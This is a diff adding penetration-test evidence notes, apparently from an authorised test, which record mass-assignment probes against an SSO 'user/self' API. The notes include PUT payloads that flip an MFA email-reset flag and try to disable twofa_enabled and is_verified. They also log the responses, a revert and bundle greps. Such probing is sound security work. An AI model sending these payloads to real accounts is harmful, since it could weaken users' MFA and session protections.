@@ -1,0 +1,49 @@
+Session 54 — mass-assignment evidence (test Account A, L2)
+Endpoint: PUT https://sso.ui.com/api/sso/v1/user/self
+Headers: Origin: https://account.ui.com ; Content-Type: application/json ; Cookie: UBIC_AUTH(Account A)
+
+Baseline GET /user/self (excerpt):
+  {"is_mfa_email_reset_opt_out":false,"session_ttl_seconds":2592000,
+   "trusted_session_ttl_seconds":31536000,"twofa_enabled":true,"is_verified":true,
+   "default_mfa":"b82c4c7d-f733-44c1-b6db-ffa6d5f8183b",
+   "default_address":"e18893fb-364c-49f1-8bd4-68d49cebb87f",
+   "uuid":"d8946fad-2b8e-4cf0-82c5-5d955b57b829"}
+
+TEST 1 request:
+  PUT /api/sso/v1/user/self
+  {"is_mfa_email_reset_opt_out":true,"session_ttl_seconds":100,
+   "should_prompt_passkey_creation":false,"passkey_creation_window_seconds":999999,
+   "uuid":"00000000-0000-0000-0000-000000000000"}
+TEST 1 response: HTTP 204
+
+Re-read GET /user/self (excerpt):
+  {"is_mfa_email_reset_opt_out":true,           <-- changed (server-managed, not in bundle)
+   "session_ttl_seconds":100,                   <-- changed (intended user setting)
+   "uuid":"d8946fad-2b8e-4cf0-82c5-5d955b57b829",   <-- unchanged (identity respected)
+   "should_prompt_passkey_creation":null,"passkey_creation_window_seconds":null}
+
+REVERT request:
+  PUT /api/sso/v1/user/self {"is_mfa_email_reset_opt_out":false,"session_ttl_seconds":2592000}
+REVERT response: HTTP 204
+Re-read: {"is_mfa_email_reset_opt_out":false,"session_ttl_seconds":2592000}  (restored)
+
+TEST 2 request:
+  PUT /api/sso/v1/user/self {"trusted_session_ttl_seconds":315360000}
+TEST 2 response: HTTP 400
+  {"trusted_session_ttl_seconds":["trusted_session_ttl_seconds must be between 86400 and 31536000."],
+   "error":"VALIDATION_ERROR"}
+  => bounded/intended setting; cannot extend beyond 1 year.
+
+TEST 3 (rate-limit hit):
+  PUT {"twofa_enabled":false} -> HTTP 429 RATE_LIMITED
+  PUT {"is_verified":false}    -> HTTP 429 RATE_LIMITED
+  PUT {"default_mfa":...}      -> HTTP 429 RATE_LIMITED
+  PUT {"default_address":...}  -> HTTP 429 RATE_LIMITED
+  (Stopped to respect the write rate limit. S40 already showed twofa_enabled/is_verified
+   posture unchanged.)
+
+Bundle greps (assets/index-bUTN-Kxd.js, account@7.17.0):
+  is_mfa_email_reset_opt_out : 0 occurrences   (server-only field)
+  trusted_session_ttl_seconds: 0 occurrences   (server-validated 86400..31536000)
+  _ct=[`first_name`,`last_name`,`email`,`username`,`session_ttl_seconds`]  (app profile save list)
+  SECURITY settings dropdown renders AppField name:`session_ttl_seconds`  (intended UI setting)
